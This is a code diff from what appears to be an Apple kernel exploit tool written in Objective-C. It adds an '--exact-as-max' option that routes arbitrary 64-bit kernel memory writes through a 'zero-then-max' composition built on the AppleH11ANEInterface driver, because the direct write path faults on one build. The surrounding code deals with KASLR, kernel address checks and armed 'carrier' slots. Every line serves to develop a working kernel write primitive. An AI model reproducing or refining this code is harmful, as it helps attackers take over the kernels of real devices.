@@ -876,6 +876,7 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
     BOOL _readPrimeOnly;
     BOOL _diagnosticReadPoison;
     BOOL _kaslrOnly;
+    BOOL _exactAsMax;
     BOOL _suppressLogging;
     uint64_t _kaslrStartTicks;
     BOOL _bulkReadSessionActive;
@@ -1650,6 +1651,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         arguments, @"--diagnostic-read64=");
     _readPrimeOnly =
         [arguments containsObject:@"--bootstrap-read-prime-only"];
+    // Direction B: route exact writes through the zero-then-max
+    // composition (2-plane carrier) instead of the 6-plane exact
+    // program, which faults in AppleH11ANEInterface on this build.
+    _exactAsMax = [arguments containsObject:@"--exact-as-max"];
     BOOL relayRearmOnly =
         [arguments containsObject:@"--relay-rearm-only"];
     BOOL resumeExactScratch = exactOnly &&
@@ -3051,6 +3056,22 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         !IsCanonicalKernelAddress(targetEnd - 1)) {
         return [self fail:@"write64_exact target window overflow"
                          code:29 error:error];
+    }
+    if (_exactAsMax) {
+        // Direction B: a pointer slot must never take the 6-plane exact route.
+        // zero-then-max reaches the same final value for any value except
+        // UINT64_MAX (where max alone already yields it) and never leaves the
+        // slot holding 0 while the carrier is armed.
+        if (![self bootstrapWrite64AtAddress:address value:value error:error]) {
+            return NO;
+        }
+        [self emit:[NSString stringWithFormat:
+            @"write64_exact PASS target=%@ value=%@ route=zero-max "
+             "probe=1 total_ms=%llu",
+            Hex64(address), Hex64(value),
+            ElapsedMilliseconds(exactStart)]];
+        _readContextReady = NO;
+        return YES;
     }
     const BOOL h12DirectZero = UsesH12NativeReadCarrier(_profile) && value == 0;
     if (UsesComposedExactWrite(_profile) && !h12DirectZero) {
